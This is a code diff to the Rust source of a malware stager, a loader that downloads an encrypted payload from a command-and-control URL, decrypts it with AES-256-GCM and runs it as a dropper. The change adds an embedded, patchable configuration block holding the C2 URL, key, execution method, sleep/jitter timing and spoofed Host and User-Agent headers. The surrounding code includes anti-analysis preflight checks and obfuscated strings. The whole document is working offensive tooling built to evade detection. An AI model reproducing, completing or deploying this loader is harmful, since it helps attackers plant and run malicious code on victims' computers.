@@ -21,16 +21,66 @@ macro_rules! debug_print {
     ($($arg:tt)*) => {};
 }
 
-/// The URL to download the encrypted payload from.
-fn get_c2_url() -> String {
-    if let Some(url) = option_env!("STAGER_URL") {
-        url.to_string()
-    } else {
-        obf_macro::obf!("http://127.0.0.1:8080/api/payload")
-    }
+#[derive(Default)]
+struct StagerConfig {
+    pub url: String,
+    pub key: String,
+    pub exec_method: String,
+    pub sleep_secs: u64,
+    pub jitter_secs: u64,
+    pub host_header: String,
+    pub user_agent: String,
 }
 
-include!(concat!(env!("OUT_DIR"), "/key.rs"));
+const STAGER_MAGIC: &[u8; 16] = b"CUMSTER_STG_CFG1";
+const STAGER_CFG_SIZE: usize = 1024;
+
+#[used]
+#[unsafe(no_mangle)]
+pub static STAGER_CONFIG_BLOCK: [u8; STAGER_CFG_SIZE + 16] = {
+    let mut block = [0u8; STAGER_CFG_SIZE + 16];
+    let mut i = 0;
+    while i < 16 {
+        block[i] = STAGER_MAGIC[i];
+        i += 1;
+    }
+    block
+};
+
+fn load_stager_config() -> StagerConfig {
+    let magic = b"CUMSTER_STG_CFG1";
+    if &STAGER_CONFIG_BLOCK[..16] == magic {
+        let data = &STAGER_CONFIG_BLOCK[16..];
+        let len = data.iter().position(|&c| c == 0).unwrap_or(data.len());
+        if len > 0 {
+            if let Ok(cfg_str) = std::str::from_utf8(&data[..len]) {
+                let parts: Vec<&str> = cfg_str.split('|').collect();
+                if parts.len() >= 5 {
+                    return StagerConfig {
+                        url: parts[0].to_string(),
+                        key: parts[1].to_string(),
+                        exec_method: parts[2].to_string(),
+                        sleep_secs: parts[3].parse().unwrap_or(0),
+                        jitter_secs: parts[4].parse().unwrap_or(0),
+                        host_header: parts.get(5).unwrap_or(&"").to_string(),
+                        user_agent: parts.get(6).unwrap_or(&"").to_string(),
+                    };
+                }
+            }
+        }
+    }
+    
+    // Fallback for debugging
+    StagerConfig {
+        url: option_env!("STAGER_URL").unwrap_or("http://127.0.0.1:8080/api/payload").to_string(),
+        key: option_env!("STAGER_KEY").unwrap_or("0000000000000000000000000000000000000000000000000000000000000000").to_string(),
+        exec_method: option_env!("STAGER_EXEC_METHOD").unwrap_or("drop").to_string(),
+        sleep_secs: option_env!("STAGER_SLEEP_SECS").and_then(|s| s.parse().ok()).unwrap_or(0),
+        jitter_secs: option_env!("STAGER_JITTER_SECS").and_then(|s| s.parse().ok()).unwrap_or(0),
+        host_header: option_env!("STAGER_HOST_HEADER").unwrap_or("").to_string(),
+        user_agent: option_env!("STAGER_USER_AGENT").unwrap_or("").to_string(),
+    }
+}
 
 
 
@@ -71,8 +121,8 @@ fn to_wide(s: &str) -> Vec<u16> {
     s.encode_utf16().chain(std::iter::once(0)).collect()
 }
 
-fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
-    let url = get_c2_url();
+fn download_payload(config: &StagerConfig) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
+    let url = &config.url;
     
     let https_scheme = obf_macro::obf!("https://");
     let http_scheme = obf_macro::obf!("http://");
@@ -102,10 +152,8 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
     let path_w = to_wide(path);
 
     let mut ua = String::new();
-    if let Some(env_ua) = option_env!("STAGER_USER_AGENT") {
-        if !env_ua.is_empty() {
-            ua = env_ua.to_string();
-        }
+    if !config.user_agent.is_empty() {
+        ua = config.user_agent.clone();
     }
     if ua.is_empty() {
         ua = obf_macro::obf!("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36");
@@ -113,11 +161,9 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
     let ua_w = to_wide(&ua);
 
     let mut headers_w: Option<Vec<u16>> = None;
-    if let Some(host) = option_env!("STAGER_HOST_HEADER") {
-        if !host.is_empty() {
-            let h = format!("Host: {}\r\n", host);
-            headers_w = Some(to_wide(&h));
-        }
+    if !config.host_header.is_empty() {
+        let h = format!("Host: {}\r\n", config.host_header);
+        headers_w = Some(to_wide(&h));
     }
 
     debug_print!("URL Parsing complete. Host: {}, Port: {}", host_str, port);
@@ -273,7 +319,7 @@ fn download_payload() -> Result<Vec<u8>, Box<dyn std::error::Error>> {
 }
 
 /// Decrypt and verify the downloaded payload.
-fn decrypt_payload(encrypted: &[u8]) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
+fn decrypt_payload(encrypted: &[u8], key: &[u8]) -> Result<Vec<u8>, Box<dyn std::error::Error>> {
     // Wire format: [12 bytes nonce] [32 bytes blake3 hash] [N bytes AES-256-GCM ciphertext]
     const HASH_LEN: usize = 32;
     const TOTAL_HEADER_LEN: usize = NONCE_LEN + HASH_LEN;
@@ -287,7 +333,7 @@ fn decrypt_payload(encrypted: &[u8]) -> Result<Vec<u8>, Box<dyn std::error::Erro
     let ciphertext = &encrypted[TOTAL_HEADER_LEN..];
 
     let cipher =
-        Aes256Gcm::new_from_slice(&PAYLOAD_KEY).map_err(|e| format!("{}: {e}", obf_macro::obf!("Invalid key")))?;
+        Aes256Gcm::new_from_slice(key).map_err(|e| format!("{}: {e}", obf_macro::obf!("Invalid key")))?;
     let nonce = Nonce::from_slice(nonce_bytes);
     let plaintext = cipher
         .decrypt(nonce, ciphertext)
@@ -298,6 +344,9 @@ fn decrypt_payload(encrypted: &[u8]) -> Result<Vec<u8>, Box<dyn std::error::Erro
 
 fn main() {
     debug_print!("Starting stager execution...");
+    
+    let config = load_stager_config();
+
     // ─── Anti-analysis: silently exit if environment is hostile ───
     if !evasion::preflight_checks() {
         debug_print!("Preflight checks failed! Exiting.");
@@ -306,30 +355,25 @@ fn main() {
     debug_print!("Preflight checks passed.");
 
     // ─── Optional Initial Sleep & Jitter ───
-    if let Some(sleep_str) = option_env!("STAGER_SLEEP_SECS")
-        && let Ok(base_sleep) = sleep_str.parse::<u64>()
-            && base_sleep > 0 {
-                let mut sleep_time = base_sleep;
-                if let Some(jitter_str) = option_env!("STAGER_JITTER_SECS")
-                    && let Ok(jitter) = jitter_str.parse::<u64>()
-                        && jitter > 0 {
-                            let tsc = unsafe { core::arch::x86_64::_rdtsc() };
-                            // 64-bit LCG (MMIX by Donald Knuth)
-                            let rand_val = tsc.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407);
-                            let offset = rand_val % (jitter * 2 + 1);
-                            if offset >= jitter {
-                                sleep_time += offset - jitter;
-                            } else {
-                                // Prevent underflow if jitter > base_sleep
-                                sleep_time = sleep_time.saturating_sub(jitter - offset);
-                            }
-                        }
-                evasion::custom_sleep(sleep_time * 1000);
+    if config.sleep_secs > 0 {
+        let mut sleep_time = config.sleep_secs;
+        if config.jitter_secs > 0 {
+            let tsc = unsafe { core::arch::x86_64::_rdtsc() };
+            // 64-bit LCG (MMIX by Donald Knuth)
+            let rand_val = tsc.wrapping_mul(6364136223846793005).wrapping_add(1442695040888963407);
+            let offset = rand_val % (config.jitter_secs * 2 + 1);
+            if offset >= config.jitter_secs {
+                sleep_time += offset - config.jitter_secs;
+            } else {
+                sleep_time = sleep_time.saturating_sub(config.jitter_secs - offset);
             }
+        }
+        evasion::custom_sleep(sleep_time * 1000);
+    }
 
     // ─── Download & decrypt ───
     debug_print!("Downloading payload from URL...");
-    let encrypted = match download_payload() {
+    let encrypted = match download_payload(&config) {
         Ok(data) => {
             debug_print!("Downloaded {} bytes.", data.len());
             data
@@ -341,7 +385,24 @@ fn main() {
     };
 
     debug_print!("Decrypting payload...");
-    let payload = match decrypt_payload(&encrypted) {
+    
+    // Parse key dynamically (Fixing cryptographic mismatch bug)
+    let mut final_key = [0u8; 32];
+    if config.key.len() == 64 {
+        // Hex encoded
+        for i in 0..32 {
+            if let Ok(b) = u8::from_str_radix(&config.key[i*2..i*2+2], 16) {
+                final_key[i] = b;
+            }
+        }
+    } else {
+        // Raw string (fallback)
+        let key_bytes = config.key.as_bytes();
+        let len = key_bytes.len().min(32);
+        final_key[..len].copy_from_slice(&key_bytes[..len]);
+    }
+
+    let payload = match decrypt_payload(&encrypted, &final_key) {
         Ok(data) => {
             debug_print!("Decrypted successfully! Plaintext size: {} bytes.", data.len());
             data
@@ -353,7 +414,7 @@ fn main() {
     };
 
     // ─── Execute payload ───
-    if option_env!("STAGER_EXEC_METHOD").unwrap_or("drop") == "hollowing" {
+    if config.exec_method == "hollowing" {
         debug_print!("Process hollowing not yet implemented, falling back to dropper...");
     }
     
